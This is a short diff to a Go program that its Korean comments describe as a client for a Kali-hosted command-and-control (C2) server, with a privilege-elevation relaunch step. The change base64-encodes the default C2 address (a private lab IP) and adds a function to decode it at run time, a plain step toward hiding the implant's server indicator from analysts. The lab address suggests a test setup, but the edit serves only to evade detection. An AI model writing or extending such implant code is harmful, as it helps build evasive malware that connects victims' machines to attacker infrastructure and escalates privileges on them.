@@ -1,6 +1,7 @@
 package main
 
 import (
+	"encoding/base64"
 	"flag"
 	"log"
 	"net"
@@ -10,11 +11,18 @@ import (
 
 const quicPort = 443
 
-// C2 주소: 빌드 시 -ldflags "-X main.defaultServer=<ip>" 로 주입 (기본 192.168.204.128)
-var defaultServer = "192.168.204.128"
+// C2 주소: 빌드 시 -ldflags "-X main.defaultServer=<base64>" 로 주입 (기본 192.168.204.128)
+var defaultServer = "MTkyLjE2OC4yMDQuMTI4"
+
+func serverAddr(v string) string {
+	if b, err := base64.StdEncoding.DecodeString(v); err == nil {
+		return string(b)
+	}
+	return v
+}
 
 func main() {
-	remote := flag.String("server", defaultServer, "kali C2 주소")
+	remote := flag.String("server", serverAddr(defaultServer), "kali C2 주소")
 	retried := flag.Bool("elevated", false, "내부용: 재실행 루프 방지")
 	flag.Parse()
 	if needsElevation(isElevated(), *retried) {
